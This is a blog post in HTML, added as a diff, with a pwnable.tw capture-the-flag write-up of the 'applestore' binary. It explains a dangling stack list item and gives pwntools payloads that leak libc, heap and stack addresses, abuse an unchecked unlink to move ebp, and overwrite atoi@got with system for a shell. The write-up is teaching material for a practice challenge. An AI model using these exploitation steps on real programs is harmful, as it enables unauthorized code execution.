@@ -1,0 +1,308 @@
+<!doctype html>
+<html lang="en" data-palette="malachite" data-f-ga4="G-ZMH6NLL7C7">
+<head>
+<meta charset="UTF-8" />
+	<meta name="viewport" content="width=device-width, initial-scale=1" /><script>try{var t=localStorage.getItem("facet-theme");if(/^(dark|light|auto)$/.test(t))document.documentElement.dataset.theme=t}catch(e){}</script>
+	<meta name="description" content="A pwnable.tw writeup: a cart item that lives on the stack, three leaks, and an unlink that moves ebp into the GOT, with a step-by-step memory trace." />
+	<meta name="author" content="Shengtuo Hu" />
+	<meta name="theme-color" content="#13161c" media="(prefers-color-scheme: dark)" />
+	<meta name="theme-color" content="#f5f7f9" media="(prefers-color-scheme: light)" />
+	<title>applestore - nu1lptr</title>
+	<link rel="canonical" href="https://shengtuo.me/blog/pwnable-tw/applestore/" /><link rel="icon" href="https://shengtuo.me/favicon.ico" sizes="32x32" />
+	<link rel="icon" href="https://shengtuo.me/favicon.svg" type="image/svg+xml" />
+	<link rel="apple-touch-icon" href="https://shengtuo.me/apple-touch-icon.png" />
+	<link rel="alternate" type="application/rss+xml" title="nu1lptr - RSS Feed" href="https://shengtuo.me/rss.xml" />
+	<link rel="alternate" type="application/atom+xml" title="nu1lptr - Atom Feed" href="https://shengtuo.me/atom.xml" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/facet.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/cast/cast-layered.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/vendor/facet/dist/icons.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/giallo.css" />
+	<link rel="stylesheet" href="https://shengtuo.me/css/site.css" />
+
+	<meta property="og:site_name" content="nu1lptr" /><meta property="og:title" content="applestore" />
+	<meta property="og:url" content="https://shengtuo.me/blog/pwnable-tw/applestore/" />
+	<meta property="og:description" content="A pwnable.tw writeup: a cart item that lives on the stack, three leaks, and an unlink that moves ebp into the GOT, with a step-by-step memory trace." />
+	<meta property="og:image" content="https://shengtuo.me/cards/blog/pwnable-tw/applestore.png" />
+	<meta property="og:locale" content="en_US" />
+	<meta property="og:type" content="article" />
+	<meta property="article:published_time" content="2026-12-23T22:40:00-08:00" />
+	<meta property="article:author" content="Shengtuo Hu" />
+	<meta property="article:tag" content="pwnable.tw" />
+	<meta property="article:tag" content="Reverse Engineering" /><meta name="twitter:card" content="summary_large_image" />
+	<meta name="twitter:title" content="applestore" />
+	<meta name="twitter:description" content="A pwnable.tw writeup: a cart item that lives on the stack, three leaks, and an unlink that moves ebp into the GOT, with a step-by-step memory trace." />
+	<meta name="twitter:image" content="https://shengtuo.me/cards/blog/pwnable-tw/applestore.png" />
+	<meta name="twitter:site" content="@nu1lptr_ext" />
+	<meta name="twitter:creator" content="@nu1lptr_ext" /><script type="application/ld+json">
+{
+	"@context": "https://schema.org",
+	"@type": "BlogPosting",
+	"@id": "https://shengtuo.me/blog/pwnable-tw/applestore/#article",
+	"mainEntityOfPage": "https://shengtuo.me/blog/pwnable-tw/applestore/",
+	"url": "https://shengtuo.me/blog/pwnable-tw/applestore/",
+	"headline": "applestore",
+	"description": "A pwnable.tw writeup: a cart item that lives on the stack, three leaks, and an unlink that moves ebp into the GOT, with a step-by-step memory trace.",
+	"datePublished": "2026-12-23T22:40:00-08:00",
+	"dateModified": "2026-12-23T22:40:00-08:00",
+	"image": "https://shengtuo.me/cards/blog/pwnable-tw/applestore.png",
+	"keywords": ["pwnable.tw","Reverse Engineering"],
+	"inLanguage": "en",
+	"author": {
+		"@type": "Person",
+		"@id": "https://shengtuo.me/#person",
+		"name": "Shengtuo Hu",
+		"url": "https://shengtuo.me/"
+	},
+	"publisher": { "@id": "https://shengtuo.me/#person" }
+}
+</script>
+
+
+
+</head>
+<body>
+  <a class="f-visually-hidden" href="#main">Skip to content</a>
+  <nav class="f-nav f-nav--fixed" aria-label="Site">
+  <a class="f-nav__brand" href="https://shengtuo.me">nu1lptr</a>
+  <a href="https://shengtuo.me/blog/" aria-current="page">Blog</a>
+  <a href="https://shengtuo.me/projects/">Projects</a>
+  <a href="https://shengtuo.me/resume/">Resume</a>
+  <button class="f-btn f-btn--quiet site-search-open" type="button" aria-label="Search" title="Search (/)" hidden>
+    <svg class="site-search-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="10.5" cy="10.5" r="6.5"/><path d="m15.5 15.5 5 5"/></svg>
+  </button>
+  <button class="f-theme-toggle" type="button" data-f-theme-toggle>Auto</button>
+</nav>
+
+  
+<main id="main" class="f-reading f-page f-prose site-post" data-f-code-ln="true" data-f-code-wrap="true" data-f-code-frame="false">
+<header class="f-reading__title">
+  <p class="f-kicker"><a href="https://shengtuo.me/blog/">nu1lptr&#39;s Blog</a></p>
+  <h1>applestore</h1>
+  <p class="f-meta site-post-meta">
+    <time datetime="2026-12-23">Dec 23, 2026</time> · 6 min read · <a href="https://shengtuo.me/tags/pwnable-tw/">pwnable.tw</a> · <a href="https://shengtuo.me/tags/reverse-engineering/">Reverse Engineering</a> · <button class="f-btn f-btn--quiet site-share" type="button">Share</button><span class="site-share-status" role="status"></span>
+  </p>
+</header>
+
+  <ul>
+<li>applestore (200 pts): <a rel="noopener external" target="_blank" href="https://pwnable.tw/challenge/#7">https://pwnable.tw/challenge/#7</a></li>
+<li>My exploit: <a rel="noopener external" target="_blank" href="https://github.com/h1994st/pwnable/blob/main/pwnable.tw/applestore/exploit.py">https://github.com/h1994st/pwnable/blob/main/pwnable.tw/applestore/exploit.py</a></li>
+</ul>
+<p><code>applestore</code> is a small shopping cart, and the cart is a doubly linked list. The bug is that one of the items in the list is a local variable. In this writeup, we use this dangling item to leak libc, heap and stack addresses, and then use the unlink in <code>delete</code> to move <code>ebp</code> into the GOT.</p>
+<h2 id="overview"><a class="zola-anchor" href="#overview" aria-label="Link to this section">#</a>
+Overview</h2>
+<p>The challenge gives us a 32-bit binary and <code>libc_32.so.6</code> (glibc 2.23).</p>
+<table><thead><tr><th>Protection</th><th>Status</th><th>What it means here</th></tr></thead><tbody>
+<tr><td>RELRO</td><td>Partial</td><td>the GOT is writable</td></tr>
+<tr><td>Canary</td><td>Yes</td><td>a plain stack overflow would not be enough</td></tr>
+<tr><td>NX</td><td>Yes</td><td>no shellcode on the stack</td></tr>
+<tr><td>PIE</td><td>No</td><td>the GOT and <code>myCart</code> are at fixed addresses</td></tr>
+</tbody></table>
+<p>The menu has five useful options: list the devices, <code>add</code>, <code>delete</code>, <code>cart</code> and <code>checkout</code>. Each item in the cart looks like this:</p>
+<pre class="giallo z-code" data-lang="c"><code data-lang="c"><span class="giallo-l"><span class="z-7">struct</span><span> item </span><span class="z-3">{</span></span>
+<span class="giallo-l"><span class="z-7">  char</span><span class="z-3">        *</span><span class="z-9">name</span><span class="z-3">;</span><span class="z-1 z-i">   // +0x0</span></span>
+<span class="giallo-l"><span class="z-7">  int</span><span class="z-9">          price</span><span class="z-3">;</span><span class="z-1 z-i">  // +0x4</span></span>
+<span class="giallo-l"><span class="z-7">  struct</span><span class="z-9"> item </span><span class="z-3">*</span><span class="z-9">next</span><span class="z-3">;</span><span class="z-1 z-i">   // +0x8</span></span>
+<span class="giallo-l"><span class="z-7">  struct</span><span class="z-9"> item </span><span class="z-3">*</span><span class="z-9">prev</span><span class="z-3">;</span><span class="z-1 z-i">   // +0xc</span></span>
+<span class="giallo-l"><span class="z-3">};</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span class="z-7">struct</span><span> item myCart</span><span class="z-3">;</span><span class="z-1 z-i">    // 0x0804b068, a dummy head in .bss</span></span></code></pre>
+<p><code>add</code> allocates an item with <code>malloc</code> and appends it to the list, <code>cart</code> walks the list and prints every item, and <code>delete</code> unlinks the item at the given index.</p>
+<h2 id="the-bug"><a class="zola-anchor" href="#the-bug" aria-label="Link to this section">#</a>
+The Bug</h2>
+<p><code>checkout</code> has a hidden bonus. If the total is exactly $7174, it adds an "iPhone 8" for $1:</p>
+<pre class="giallo z-code" data-lang="c" data-name="checkout (decompiled)"><code data-lang="c" data-name="checkout (decompiled)"><span class="giallo-l"><span class="z-7">struct</span><span> item item</span><span class="z-3">;</span><span class="z-1 z-i">  // ebp-0x20, a local variable!</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span class="z-7">int</span><span> total </span><span class="z-3">=</span><span class="z-2"> cart</span><span class="z-3">();</span></span>
+<span class="giallo-l"><span class="z-3 z-i">if</span><span class="z-3"> (</span><span>total </span><span class="z-3">==</span><span class="z-10"> 7174</span><span class="z-3">) {</span></span>
+<span class="giallo-l"><span class="z-2">  puts</span><span class="z-3">(&quot;</span><span class="z-6">*: iPhone 8 - $1</span><span class="z-3">&quot;);</span></span>
+<span class="giallo-l"><span class="z-2">  asprintf</span><span class="z-3">(&amp;</span><span>item</span><span class="z-3">.</span><span>name</span><span class="z-3">, &quot;</span><span class="z-9">%s</span><span class="z-3">&quot;, &quot;</span><span class="z-6">iPhone 8</span><span class="z-3">&quot;);</span></span>
+<span class="giallo-l"><span>  item</span><span class="z-3">.</span><span>price</span><span class="z-3"> =</span><span class="z-10"> 1</span><span class="z-3">;</span></span>
+<span class="giallo-l"><span class="z-2">  insert</span><span class="z-3">(&amp;</span><span class="z-9">item</span><span class="z-3">);</span></span>
+<span class="giallo-l"><span class="z-9">  total</span><span class="z-3">++;</span></span>
+<span class="giallo-l"><span class="z-3">}</span></span></code></pre>
+<p>The other items come from <code>malloc</code>, but this one is on the stack of <code>checkout</code>. After <code>checkout</code> returns, its address is still in the list.</p>
+<p>To reach this path, we need a combination of prices that adds up to 7174. We can ask <a rel="noopener external" target="_blank" href="https://github.com/Z3Prover/z3">Z3</a> to find one:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-3 z-i">from</span><span> z3</span><span class="z-3 z-i"> import</span><span> Ints</span><span class="z-3">,</span><span> Solver</span><span class="z-3">,</span><span> sat</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>prices</span><span class="z-3"> = [</span><span class="z-10">199</span><span class="z-3">,</span><span class="z-10"> 299</span><span class="z-3">,</span><span class="z-10"> 499</span><span class="z-3">,</span><span class="z-10"> 399</span><span class="z-3">,</span><span class="z-10"> 199</span><span class="z-3">]</span><span class="z-1 z-i">  # device 1 to 5</span></span>
+<span class="giallo-l"><span>counts</span><span class="z-3"> =</span><span class="z-2"> Ints</span><span class="z-3">(&quot;</span><span class="z-6">iphone6 iphone6_plus ipad_air2 ipad_mini3 ipod_touch</span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>s</span><span class="z-3"> =</span><span class="z-2"> Solver</span><span class="z-3">()</span></span>
+<span class="giallo-l"><span>s</span><span class="z-3">.</span><span class="z-2">add</span><span class="z-3">([</span><span class="z-2">c</span><span class="z-3"> &gt;=</span><span class="z-10"> 0</span><span class="z-3 z-i"> for</span><span class="z-2"> c</span><span class="z-3 z-i"> in</span><span class="z-2"> counts</span><span class="z-3">])</span></span>
+<span class="giallo-l"><span>s</span><span class="z-3">.</span><span class="z-2">add</span><span class="z-3">(</span><span class="z-2">sum</span><span class="z-3">(</span><span class="z-2">p</span><span class="z-3"> *</span><span class="z-2"> c</span><span class="z-3 z-i"> for</span><span class="z-2"> p</span><span class="z-3">,</span><span class="z-2"> c</span><span class="z-3 z-i"> in</span><span class="z-2"> zip</span><span class="z-3">(</span><span class="z-2">prices</span><span class="z-3">,</span><span class="z-2"> counts</span><span class="z-3">)) ==</span><span class="z-10"> 7174</span><span class="z-3">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span class="z-3 z-i">assert</span><span> s</span><span class="z-3">.</span><span class="z-2">check</span><span class="z-3">() ==</span><span> sat</span></span>
+<span class="giallo-l"><span class="z-2">print</span><span class="z-3">(</span><span class="z-2">s</span><span class="z-3">.</span><span class="z-2">model</span><span class="z-3">())</span></span></code></pre>
+<blockquote class="markdown-alert-note">
+<p>The package name is <code>z3-solver</code>, not <code>z3</code>, which is an unrelated package on PyPI.</p>
+</blockquote>
+<p>We can run the script without installing anything into the project:</p>
+<pre class="giallo z-code" data-lang="shellscript"><code data-lang="shellscript"><span class="giallo-l"><span class="z-12">uv</span><span class="z-6"> run --no-project --with z3-solver python solve.py</span></span></code></pre>
+<p>Output:</p>
+<pre class="giallo z-code" data-lang="plain"><code data-lang="plain"><span class="giallo-l"><span>[ipad_air2 = 0,</span></span>
+<span class="giallo-l"><span> iphone6 = 0,</span></span>
+<span class="giallo-l"><span> ipod_touch = 6,</span></span>
+<span class="giallo-l"><span> ipad_mini3 = 0,</span></span>
+<span class="giallo-l"><span> iphone6_plus = 20]</span></span></code></pre>
+<p>An iPod Touch and an iPhone 6 have the same price ($199), so I use six iPhone 6 and twenty iPhone 6 Plus ($299) instead: <code>199 * 6 + 299 * 20 = 7174</code>.</p>
+<p>There are many other solutions, but all of them have exactly 26 items. Every price is one dollar less than a multiple of 100, so <code>n</code> items cost <code>100 * k - n</code>. To get 7174, <code>n</code> has to be 26 (126 items would already be too expensive). So, the item on the stack is always the 27th one. Note that, the heap offsets below are for my combination.</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-3 z-i">for</span><span> _</span><span class="z-3 z-i"> in</span><span class="z-2"> range</span><span class="z-3">(</span><span class="z-10">6</span><span class="z-3">):</span></span>
+<span class="giallo-l"><span class="z-2">    add</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-3 z-i">for</span><span> _</span><span class="z-3 z-i"> in</span><span class="z-2"> range</span><span class="z-3">(</span><span class="z-10">20</span><span class="z-3">):</span></span>
+<span class="giallo-l"><span class="z-2">    add</span><span class="z-3">(</span><span class="z-10">2</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">checkout</span><span class="z-3">()</span></span></code></pre><h2 id="controlling-the-27th-item"><a class="zola-anchor" href="#controlling-the-27th-item" aria-label="Link to this section">#</a>
+Controlling the 27th Item</h2>
+<p><code>handler</code> runs the menu loop and calls <code>add</code>, <code>delete</code>, <code>cart</code> and <code>checkout</code> from the same stack depth, so all of them have the same <code>ebp</code>. The item is at <code>ebp-0x20</code>. Meanwhile, <code>cart</code> and <code>delete</code> read our input into a buffer at <code>ebp-0x22</code>:</p>
+<pre class="giallo z-code" data-lang="c"><code data-lang="c"><span class="giallo-l"><span class="z-7">char</span><span> buf</span><span class="z-3">[</span><span class="z-10">0x16</span><span class="z-3">];</span><span class="z-1 z-i">       // ebp-0x22</span></span>
+<span class="giallo-l"><span class="z-2">my_read</span><span class="z-3">(</span><span>buf</span><span class="z-3">,</span><span class="z-10"> 0x15</span><span class="z-3">);</span></span></code></pre>
+<p>The buffer starts only two bytes below the item. <code>cart</code> just checks if <code>buf[0]</code> is <code>y</code>, and <code>delete</code> passes the buffer to <code>atoi</code>. Therefore, we can send <code>y\x00</code> or <code>2\x00</code> first, and the next 16 bytes exactly cover <code>name</code>, <code>price</code>, <code>next</code> and <code>prev</code>.</p>
+<table><thead><tr><th>Offset</th><th><code>checkout</code></th><th><code>cart</code> / <code>delete</code></th><th>What we send</th></tr></thead><tbody>
+<tr><td><code>ebp-0x22</code></td><td></td><td><code>buf[0:2]</code></td><td><code>y\x00</code> or <code>2\x00</code></td></tr>
+<tr><td><code>ebp-0x20</code></td><td><code>item.name</code></td><td><code>buf[2:6]</code></td><td>fake <code>name</code></td></tr>
+<tr><td><code>ebp-0x1c</code></td><td><code>item.price</code></td><td><code>buf[6:10]</code></td><td>fake <code>price</code></td></tr>
+<tr><td><code>ebp-0x18</code></td><td><code>item.next</code></td><td><code>buf[10:14]</code></td><td>fake <code>next</code></td></tr>
+<tr><td><code>ebp-0x14</code></td><td><code>item.prev</code></td><td><code>buf[14:18]</code></td><td>fake <code>prev</code></td></tr>
+<tr><td><code>ebp-0xc</code></td><td>canary</td><td>canary</td><td>not reached</td></tr>
+</tbody></table>
+<p>Note that, there is no overflow here. <code>my_read</code> reads at most <code>0x15</code> bytes, so the canary is never touched.</p>
+<h2 id="step-by-step"><a class="zola-anchor" href="#step-by-step" aria-label="Link to this section">#</a>
+Step by Step</h2>
+<p>Before going through the exploit, here is the whole process. Every value comes from one run under gdb, with ASLR off. Use the buttons, or the arrow keys after clicking one of them.</p>
+<figure class="f-figure f-figure--bare f-wide">
+<div class="f-trace" data-f-trace="trace.json"><p>This step-by-step memory trace needs JavaScript.</p></div>
+<figcaption>The GOT, myCart, the heap items and the shared stack frame, one dword per row. The binary was loaded with the challenge's libc; the remote addresses are different, but the offsets are the same.</figcaption>
+</figure>
+<h2 id="leaking-addresses"><a class="zola-anchor" href="#leaking-addresses" aria-label="Link to this section">#</a>
+Leaking Addresses</h2>
+<p>The binary has no PIE, so we already know the addresses of the GOT and <code>myCart</code>. However, with ASLR, libc, the heap and the stack are at different addresses in every run. We need all three:</p>
+<table><thead><tr><th>Leak</th><th>What we get</th><th>Why we need it</th></tr></thead><tbody>
+<tr><td>libc</td><td>the address of <code>system</code></td><td>to replace <code>atoi@got</code></td></tr>
+<tr><td>stack</td><td>the shared <code>ebp</code></td><td>to overwrite the <code>ebp</code> saved by <code>delete</code></td></tr>
+<tr><td>heap</td><td>the address of item 26</td><td>to leak the stack: its <code>next</code> points to the item on the stack</td></tr>
+</tbody></table>
+<p>The heap address is not used in the final payloads. It is only a step to the stack address, so we have to call <code>cart</code> twice: the first call leaks libc and heap, and the second one leaks the stack.</p>
+<p><code>cart</code> prints each item with <code>printf("%d: %s - $%d\n", ...)</code>. If we control <code>name</code>, <code>%s</code> prints the bytes at any address we choose, until the first zero byte.</p>
+<h3 id="libc-and-heap"><a class="zola-anchor" href="#libc-and-heap" aria-label="Link to this section">#</a>
+libc and heap</h3>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>payload</span><span class="z-3"> =</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">y</span><span>\x00</span><span class="z-3">&quot; +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-2">exe</span><span class="z-3">.</span><span class="z-9">got</span><span class="z-3">[&quot;</span><span class="z-6">puts</span><span class="z-3">&quot;]) +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">) +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-2">head_next_addr</span><span class="z-3">) +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">cart</span><span class="z-3">(</span><span class=" z-i">payload</span><span class="z-3">=</span><span class="z-2">payload</span><span class="z-3">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">recvuntil</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">27: </span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span>leaked_puts</span><span class="z-3"> =</span><span class="z-2"> u32</span><span class="z-3">(</span><span class="z-2">io</span><span class="z-3">.</span><span class="z-2">recv</span><span class="z-3">(</span><span class="z-10">4</span><span class="z-3">))</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-3">.</span><span class="z-9">address</span><span class="z-3"> =</span><span> leaked_puts</span><span class="z-3"> -</span><span> libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">puts</span><span class="z-3">&quot;]</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">recvuntil</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">28: </span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span>leaked_heap</span><span class="z-3"> =</span><span class="z-2"> u32</span><span class="z-3">(</span><span class="z-2">io</span><span class="z-3">.</span><span class="z-2">recv</span><span class="z-3">(</span><span class="z-10">4</span><span class="z-3">)) -</span><span> item1_heap_offset</span><span class="z-1 z-i">  # 0x490</span></span></code></pre>
+<p>This payload leaks two addresses at once:</p>
+<ol>
+<li><code>name</code> is <code>puts@got</code>, so item 27 prints the address of <code>puts</code>.</li>
+<li><code>next</code> is <code>&amp;myCart.next</code> (<code>0x0804b070</code>), so <code>cart</code> continues to walk and takes this address as item 28. Its <code>name</code> is the value of <code>myCart.next</code>, i.e., the address of the first item. The first field of that item is its own <code>name</code> pointer, which is a heap address.</li>
+</ol>
+<p>The <code>next</code> field of this fake item 28 is right after <code>myCart</code>. It is zero, so the walk stops there without a crash. The offset <code>0x490</code> is where the name string of the first item is, relative to the heap base.</p>
+<h3 id="stack"><a class="zola-anchor" href="#stack" aria-label="Link to this section">#</a>
+Stack</h3>
+<p>The 26th item is a normal heap item, and its <code>next</code> points to the item on the stack. We already know the heap base, so we can read this field. It is at offset <code>0x8b0</code>.</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>payload</span><span class="z-3"> = (</span></span>
+<span class="giallo-l"><span class="z-7">    b</span><span class="z-3">&quot;</span><span class="z-6">y</span><span>\x00</span><span class="z-3">&quot;</span></span>
+<span class="giallo-l"><span class="z-3">    +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-2">leaked_heap</span><span class="z-3"> +</span><span class="z-2"> item26_next_heap_offset</span><span class="z-3">)</span><span class="z-1 z-i">  # 0x8b0</span></span>
+<span class="giallo-l"><span class="z-3">    +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-3">    +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-2">head_next_addr</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-3">    +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">cart</span><span class="z-3">(</span><span class=" z-i">payload</span><span class="z-3">=</span><span class="z-2">payload</span><span class="z-3">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">recvuntil</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">27: </span><span class="z-3">&quot;)</span></span>
+<span class="giallo-l"><span>leaked_ebp</span><span class="z-3"> =</span><span class="z-2"> u32</span><span class="z-3">(</span><span class="z-2">io</span><span class="z-3">.</span><span class="z-2">recv</span><span class="z-3">(</span><span class="z-10">4</span><span class="z-3">)) +</span><span class="z-7"> 0x</span><span class="z-10">20</span></span></code></pre>
+<p>The item is at <code>ebp-0x20</code>, so adding <code>0x20</code> gives us the <code>ebp</code> shared by all these functions.</p>
+<h2 id="unlink"><a class="zola-anchor" href="#unlink" aria-label="Link to this section">#</a>
+Unlink</h2>
+<p><code>delete</code> removes an item without any check:</p>
+<pre class="giallo z-code" data-lang="c" data-name="delete (decompiled)"><code data-lang="c" data-name="delete (decompiled)"><span class="giallo-l"><span class="z-7">struct</span><span> item </span><span class="z-3">*</span><span>next </span><span class="z-3">=</span><span> cur</span><span class="z-3">-&gt;</span><span>next</span><span class="z-3">;</span></span>
+<span class="giallo-l"><span class="z-7">struct</span><span> item </span><span class="z-3">*</span><span>prev </span><span class="z-3">=</span><span> cur</span><span class="z-3">-&gt;</span><span>prev</span><span class="z-3">;</span></span>
+<span class="giallo-l"><span class="z-3 z-i">if</span><span class="z-3"> (</span><span>prev</span><span class="z-3">)</span><span> prev</span><span class="z-3">-&gt;</span><span>next </span><span class="z-3">=</span><span> next</span><span class="z-3">;</span><span class="z-1 z-i">  // *(prev + 0x8) = next</span></span>
+<span class="giallo-l"><span class="z-3 z-i">if</span><span class="z-3"> (</span><span>next</span><span class="z-3">)</span><span> next</span><span class="z-3">-&gt;</span><span>prev </span><span class="z-3">=</span><span> prev</span><span class="z-3">;</span><span class="z-1 z-i">  // *(next + 0xc) = prev</span></span></code></pre>
+<p>We control both <code>next</code> and <code>prev</code>, so we have two writes. The first idea is to write <code>system</code> into <code>atoi@got</code>. However, it does not work: each pointer is not only a value, but also the target of the other write. If <code>next</code> is <code>system</code>, the second write goes to the code of libc, which is read-only, and the program crashes.</p>
+<p>So, both pointers have to point to writable memory. Instead of the GOT, we overwrite the <code>ebp</code> saved by <code>delete</code>:</p>
+<ul>
+<li><code>next = ebp - 0xc</code>, so that <code>next-&gt;prev</code> is exactly the saved <code>ebp</code>.</li>
+<li><code>prev = asprintf@got + 0x22</code>, which is the new value of <code>ebp</code>.</li>
+</ul>
+<p>The other write, <code>prev-&gt;next = next</code>, goes to <code>0x0804b066</code>. This is in <code>.bss</code> and covers a part of <code>myCart.name</code>, which nobody reads.</p>
+<p>Before sending the payload, I delete the first item 25 times, so the item on the stack becomes item 2. The index then needs only one character, and <code>2\x00</code> fits in the two bytes before the item.</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span class="z-3 z-i">for</span><span> _</span><span class="z-3 z-i"> in</span><span class="z-2"> range</span><span class="z-3">(</span><span class="z-10">25</span><span class="z-3">):</span></span>
+<span class="giallo-l"><span class="z-2">    delete</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>payload</span><span class="z-3"> = (</span></span>
+<span class="giallo-l"><span class="z-7">    b</span><span class="z-3">&quot;</span><span class="z-6">2</span><span>\x00</span><span class="z-3">&quot;</span></span>
+<span class="giallo-l"><span class="z-3">    +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-2">exe</span><span class="z-3">.</span><span class="z-9">got</span><span class="z-3">[&quot;</span><span class="z-6">puts</span><span class="z-3">&quot;])</span></span>
+<span class="giallo-l"><span class="z-3">    +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-10">1</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-3">    +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-2">leaked_ebp</span><span class="z-3"> -</span><span class="z-7"> 0x</span><span class="z-10">C</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-3">    +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-2">exe</span><span class="z-3">.</span><span class="z-9">got</span><span class="z-3">[&quot;</span><span class="z-6">asprintf</span><span class="z-3">&quot;] +</span><span class="z-7"> 0x</span><span class="z-10">22</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">delete</span><span class="z-3">(</span><span class="z-10">2</span><span class="z-3">,</span><span class=" z-i"> payload</span><span class="z-3">=</span><span class="z-2">payload</span><span class="z-3">)</span></span></code></pre>
+<p><code>delete</code> also prints the name of the removed item, so <code>name</code> has to be a readable address. Here, I use <code>puts@got</code> again.</p>
+<h2 id="getting-a-shell"><a class="zola-anchor" href="#getting-a-shell" aria-label="Link to this section">#</a>
+Getting a Shell</h2>
+<p>When <code>delete</code> returns, <code>leave</code> pops our value into <code>ebp</code>. The return address is not changed, so the program goes back to <code>handler</code> as usual. But <code>handler</code> also reads the menu choice into <code>ebp-0x22</code>, which is now <code>asprintf@got</code>:</p>
+<pre class="giallo z-code" data-lang="plain"><code data-lang="plain"><span class="giallo-l"><span>ebp - 0x22 = (asprintf@got + 0x22) - 0x22 = asprintf@got</span></span></code></pre>
+<p>In other words, the next menu choice is written into the GOT. <code>atoi@got</code> is right after <code>asprintf@got</code>, and <code>handler</code> calls <code>atoi</code> on the same buffer immediately.</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>payload</span><span class="z-3"> =</span><span class="z-7"> b</span><span class="z-3">&quot;</span><span class="z-6">sh</span><span>\x00\x00</span><span class="z-3">&quot; +</span><span class="z-2"> p32</span><span class="z-3">(</span><span class="z-2">libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">system</span><span class="z-3">&quot;])</span></span>
+<span class="giallo-l"><span>io</span><span class="z-3">.</span><span class="z-2">sendlineafter</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">&gt; </span><span class="z-3">&quot;,</span><span class="z-2"> payload</span><span class="z-3">)</span></span></code></pre>
+<p>The first four bytes replace <code>asprintf@got</code>, which we no longer need, with the string <code>sh</code>. The next four bytes replace <code>atoi@got</code> with <code>system</code>. Then, <code>atoi(buf)</code> becomes <code>system("sh")</code>, and we get a shell.</p>
+<h2 id="references"><a class="zola-anchor" href="#references" aria-label="Link to this section">#</a>
+References</h2>
+<ul>
+<li><a rel="noopener external" target="_blank" href="https://xuanxuanblingbling.github.io/ctf/pwn/2020/03/06/applestore/">xuanxuanblingbling's writeup of applestore</a></li>
+</ul>
+
+  
+<nav class="site-prev-next" aria-label="More posts"><a href="https://shengtuo.me/blog/chromatron-remake/">← Older: Playing Chromatron Again, Twenty Years Later</a><a href="https://shengtuo.me/blog/http3-illustrated/">Newer: HTTP/3, Illustrated →</a>
+</nav>
+
+<section class="site-comments" aria-labelledby="comments-title">
+  <h2 id="comments-title">Comments</h2>
+  <div class="giscus" id="comments"
+    data-repo="h1994st/h1994st.github.io" data-repo-id="MDEwOlJlcG9zaXRvcnk1NDYyMzcwMw=="
+    data-category="Announcements" data-category-id="DIC_kwDOA0F9184DOYmm"
+    data-mapping="specific" data-term="blog/pwnable-tw/applestore/" data-strict="1"
+    data-input-position="top" data-lang="en"
+    data-theme-dark="https://shengtuo.me/css/giscus/dark.css"
+    data-theme-light="https://shengtuo.me/css/giscus/light.css">
